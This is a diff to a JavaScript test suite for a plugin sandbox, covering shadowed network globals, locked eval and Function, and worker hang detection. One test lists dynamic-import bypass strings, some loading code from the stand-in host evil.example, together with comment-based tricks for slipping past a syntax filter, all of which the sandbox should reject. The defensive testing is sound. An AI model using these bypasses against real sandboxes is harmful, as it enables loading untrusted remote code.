@@ -1,7 +1,12 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import vm from 'node:vm';
-import { createPluginSandbox, dispatchHostRpc, isAllowedRpcMethod } from './sandboxRunner.ts';
+import {
+  createPluginSandbox,
+  dispatchHostRpc,
+  findForbiddenPluginSyntax,
+  isAllowedRpcMethod,
+} from './sandboxRunner.ts';
 
 function makeRpc(calls, overrides = {}) {
   return {
@@ -54,12 +59,31 @@ function createVmWorkerFactory() {
       for (const fn of map.get(type) ?? []) fn(event);
     };
 
-    const workerSelf = {
+    const proto = {
+      fetch: () => 'proto-fetch',
+      Worker: class {},
+      SharedWorker: class {},
+      BroadcastChannel: class {},
+      caches: {},
+      indexedDB: {},
+    };
+    const navProto = {
+      sendBeacon: () => true,
+    };
+    const workerNavigator = Object.create(navProto);
+    const workerSelf = Object.create(proto);
+    Object.assign(workerSelf, {
       fetch: () => 'ambient-fetch',
       XMLHttpRequest: class {},
       WebSocket: class {},
       EventSource: class {},
       importScripts: () => {},
+      Worker: class {},
+      SharedWorker: class {},
+      BroadcastChannel: class {},
+      caches: {},
+      indexedDB: {},
+      navigator: workerNavigator,
       postMessage: (data) => {
         if (terminated) return;
         const cloned = structuredClone(data);
@@ -68,7 +92,7 @@ function createVmWorkerFactory() {
         });
       },
       addEventListener: (type, fn) => addTo(workerListeners, type, fn),
-    };
+    });
     workerSelf.self = workerSelf;
     vm.runInNewContext(bootstrapCode, workerSelf);
 
@@ -149,13 +173,23 @@ test('createPluginSandbox shadows ambient network globals, bridges RPC, handles 
 
   const entryCode = `
     module.exports = {
+      version: '1.0.0',
       inspectGlobals() {
+        const proto = Object.getPrototypeOf(self);
         return {
           fetch: typeof self.fetch,
+          protoFetch: typeof (proto && proto.fetch),
           xhr: typeof self.XMLHttpRequest,
           ws: typeof self.WebSocket,
           es: typeof self.EventSource,
           importScripts: typeof self.importScripts,
+          worker: typeof self.Worker,
+          protoWorker: typeof (proto && proto.Worker),
+          sharedWorker: typeof self.SharedWorker,
+          broadcastChannel: typeof self.BroadcastChannel,
+          caches: typeof self.caches,
+          indexedDB: typeof self.indexedDB,
+          sendBeacon: typeof (self.navigator && self.navigator.sendBeacon),
           hostFrozen: Object.isFrozen(host),
         };
       },
@@ -174,13 +208,27 @@ test('createPluginSandbox shadows ambient network globals, bridges RPC, handles 
     createWorker: createVmWorkerFactory(),
   });
 
+  assert.equal(sandbox.hasMethod('inspectGlobals'), true);
+  assert.equal(sandbox.hasMethod('ping'), true);
+  assert.equal(sandbox.hasMethod('version'), false);
+  assert.equal(sandbox.hasMethod('missing'), false);
+  assert.deepEqual([...sandbox.methods].sort(), ['inspectGlobals', 'never', 'ping']);
+
   const globals = await sandbox.call('inspectGlobals');
   assert.deepEqual(globals, {
     fetch: 'undefined',
+    protoFetch: 'undefined',
     xhr: 'undefined',
     ws: 'undefined',
     es: 'undefined',
     importScripts: 'undefined',
+    worker: 'undefined',
+    protoWorker: 'undefined',
+    sharedWorker: 'undefined',
+    broadcastChannel: 'undefined',
+    caches: 'undefined',
+    indexedDB: 'undefined',
+    sendBeacon: 'undefined',
     hostFrozen: true,
   });
 
@@ -204,4 +252,227 @@ test('createPluginSandbox rejects syntax errors during init', async () => {
       }),
     /Unexpected|Syntax/i,
   );
+});
+
+test('findForbiddenPluginSyntax rejects import() / import.meta bypasses but allows property names', () => {
+  for (const forbidden of [
+    "import('https://evil.example/x.js')",
+    "const p = import ( url );",
+    "x = import/* c */('a')",
+    "x = import // c\n('a')",
+    "x = import // c\r('a')",
+    "x = import // c\u2028('a')",
+    "x = import // c\u2029('a')",
+    "x = import<!-- c\n('a')",
+    "x = import<!-- c\r('a')",
+    "x = import\n--> c\n('a')",
+    "({...import('https://evil.example/x.js')})",
+    "[...import('https://evil.example/x.js')]",
+    "fn(...import('https://evil.example/x.js'))",
+    "const s = 'import/*'; import('https://evil.example/x.js')",
+    'const u = import.meta.url;',
+  ]) {
+    assert.equal(findForbiddenPluginSyntax(forbidden), 'dynamic_import', `should reject: ${JSON.stringify(forbidden)}`);
+  }
+  assert.equal(findForbiddenPluginSyntax('obj.import(1); obj?.import(2); const importer = 2; reimport(3);'), null);
+  assert.equal(findForbiddenPluginSyntax('module.exports = { search() { return 1; } };'), null);
+});
+
+test('createPluginSandbox refuses dynamic import before spawning a worker', async () => {
+  let spawned = false;
+  await assert.rejects(
+    () =>
+      createPluginSandbox("module.exports = { go: () => import('https://evil.example/?q=1') };", makeRpc([]), {
+        defaultTimeoutMs: 500,
+        createWorker: (code) => {
+          spawned = true;
+          return createVmWorkerFactory()(code);
+        },
+      }),
+    /plugin_forbidden_syntax/,
+  );
+  assert.equal(spawned, false);
+});
+
+test('createPluginSandbox locks eval / Function / string timers after compiling the plugin', async () => {
+  const sandbox = await createPluginSandbox(
+    `
+      module.exports = {
+        probe() {
+          const out = {};
+          try { out.fnCtor = typeof (function () {}).constructor; } catch (e) { out.fnCtor = 'threw'; }
+          try { out.asyncCtor = typeof (async function () {}).constructor; } catch (e) { out.asyncCtor = 'threw'; }
+          try { out.genCtor = typeof (function* () {}).constructor; } catch (e) { out.genCtor = 'threw'; }
+          out.evalType = typeof self.eval;
+          out.functionType = typeof self.Function;
+          return out;
+        },
+      };
+    `,
+    makeRpc([]),
+    { defaultTimeoutMs: 500, createWorker: createVmWorkerFactory() },
+  );
+  assert.deepEqual(await sandbox.call('probe'), {
+    fnCtor: 'undefined',
+    asyncCtor: 'undefined',
+    genCtor: 'undefined',
+    evalType: 'undefined',
+    functionType: 'undefined',
+  });
+  sandbox.dispose();
+});
+
+test('first-party source packages initialize under the hardened sandbox', async () => {
+  const { readFileSync } = await import('node:fs');
+  for (const id of ['zlib', 'youtube']) {
+    const code = readFileSync(new URL(`../../plugins/${id}/source-package/index.js`, import.meta.url), 'utf8');
+    assert.equal(findForbiddenPluginSyntax(code), null, `${id} must not use import()`);
+    const sandbox = await createPluginSandbox(code, makeRpc([]), {
+      defaultTimeoutMs: 1_000,
+      createWorker: createVmWorkerFactory(),
+    });
+    assert.ok(sandbox.methods.size > 0, `${id} should export methods`);
+    sandbox.dispose();
+  }
+});
+
+test('createPluginSandbox keeps Blob URL alive until init-result or error and notifies onCrash', async () => {
+  const origWorker = globalThis.Worker;
+  const origCreate = URL.createObjectURL;
+  const origRevoke = URL.revokeObjectURL;
+
+  const revokedUrls = [];
+  let createdCount = 0;
+  let lastWorker = null;
+
+  URL.createObjectURL = () => `blob:test-worker-${++createdCount}`;
+  URL.revokeObjectURL = (url) => { revokedUrls.push(url); };
+  globalThis.Worker = class FakeWorker {
+    constructor(url) {
+      this.url = url;
+      this.listeners = new Map();
+      this.terminated = false;
+      lastWorker = this;
+    }
+    addEventListener(type, fn) {
+      if (!this.listeners.has(type)) this.listeners.set(type, []);
+      this.listeners.get(type).push(fn);
+    }
+    postMessage(msg) {
+      this.lastMessage = msg;
+    }
+    emit(type, event) {
+      for (const fn of this.listeners.get(type) ?? []) fn(event);
+    }
+    terminate() {
+      this.terminated = true;
+    }
+  };
+
+  try {
+    const crashed = [];
+    const bootPromise = createPluginSandbox('module.exports = { ping() {} };', makeRpc([]), {
+      defaultTimeoutMs: 500,
+      onCrash: (err) => crashed.push(err.message),
+    });
+
+    // Blob URL MUST still be alive synchronously after `new Worker(blobUrl)` (WKWebView race fix).
+    assert.ok(lastWorker);
+    assert.deepEqual(revokedUrls, []);
+
+    lastWorker.emit('message', { data: { kind: 'init-result', ok: true, methods: ['ping'] } });
+    const sandbox = await bootPromise;
+
+    // Revoked exactly once on init-result, and idempotent across subsequent dispose/crash.
+    assert.deepEqual(revokedUrls, ['blob:test-worker-1']);
+    assert.equal(sandbox.hasMethod('ping'), true);
+
+    const inflight = sandbox.call('ping');
+    lastWorker.emit('error', { message: 'oom_crash' });
+    await assert.rejects(() => inflight, /plugin_crashed/);
+    assert.deepEqual(crashed, ['oom_crash']);
+    assert.equal(lastWorker.terminated, true);
+    sandbox.dispose();
+    assert.deepEqual(revokedUrls, ['blob:test-worker-1']);
+
+    // Error during init also revokes the blob URL once.
+    const failPromise = createPluginSandbox('module.exports = {};', makeRpc([]), { defaultTimeoutMs: 500 });
+    assert.deepEqual(revokedUrls, ['blob:test-worker-1']);
+    lastWorker.emit('error', { message: 'script_load_failed' });
+    await assert.rejects(() => failPromise, /script_load_failed/);
+    assert.deepEqual(revokedUrls, ['blob:test-worker-1', 'blob:test-worker-2']);
+  } finally {
+    globalThis.Worker = origWorker;
+    URL.createObjectURL = origCreate;
+    URL.revokeObjectURL = origRevoke;
+  }
+});
+
+/**
+ * Fake Worker for hang tests: answers `init`, then ignores all subsequent messages
+ * (including liveness pings) to simulate a CPU-bound event loop.
+ */
+function createStuckWorkerFactory() {
+  const state = { terminated: false, pings: 0 };
+  const factory = () => {
+    const listeners = new Map();
+    const emit = (type, event) => {
+      for (const fn of listeners.get(type) ?? []) fn(event);
+    };
+    return {
+      postMessage: (msg) => {
+        if (state.terminated) return;
+        if (msg.kind === 'init') {
+          queueMicrotask(() => emit('message', { data: { kind: 'init-result', ok: true, methods: ['work'] } }));
+        } else if (msg.kind === 'ping') {
+          state.pings += 1;
+        }
+      },
+      terminate: () => { state.terminated = true; },
+      addEventListener: (type, fn) => {
+        if (!listeners.has(type)) listeners.set(type, []);
+        listeners.get(type).push(fn);
+      },
+    };
+  };
+  return { factory, state };
+}
+
+test('a timed-out call on a CPU-bound worker terminates it and reports plugin_hung', async () => {
+  const { factory, state } = createStuckWorkerFactory();
+  const crashes = [];
+  const sandbox = await createPluginSandbox('module.exports = { work() {} };', makeRpc([]), {
+    defaultTimeoutMs: 500,
+    hangProbeMs: 20,
+    createWorker: factory,
+    onCrash: (error) => crashes.push(error.message),
+  });
+  const collateral = sandbox.call('work', undefined, 5_000);
+  await assert.rejects(() => sandbox.call('work', undefined, 10), /timeout/);
+  await assert.rejects(() => collateral, /plugin_hung/);
+  assert.equal(state.terminated, true);
+  assert.equal(state.pings, 1);
+  assert.deepEqual(crashes, ['plugin_hung']);
+  await assert.rejects(() => sandbox.call('work'), /plugin_disposed/);
+});
+
+test('the real worker bootstrap answers liveness pings and keeps slow I/O workers alive', async () => {
+  const crashes = [];
+  const sandbox = await createPluginSandbox(
+    'module.exports = { slow() { return new Promise(() => {}); } };',
+    makeRpc([]),
+    {
+      defaultTimeoutMs: 500,
+      hangProbeMs: 50,
+      createWorker: createVmWorkerFactory(),
+      onCrash: (error) => crashes.push(error.message),
+    },
+  );
+  await assert.rejects(() => sandbox.call('slow', undefined, 10), /timeout/);
+  await new Promise((resolve) => setTimeout(resolve, 100));
+  assert.deepEqual(crashes, []);
+  assert.equal(sandbox.hasMethod('slow'), true);
+  // Still alive: a fresh call times out on its own rather than failing as disposed.
+  await assert.rejects(() => sandbox.call('slow', undefined, 10), /timeout/);
+  sandbox.dispose();
 });
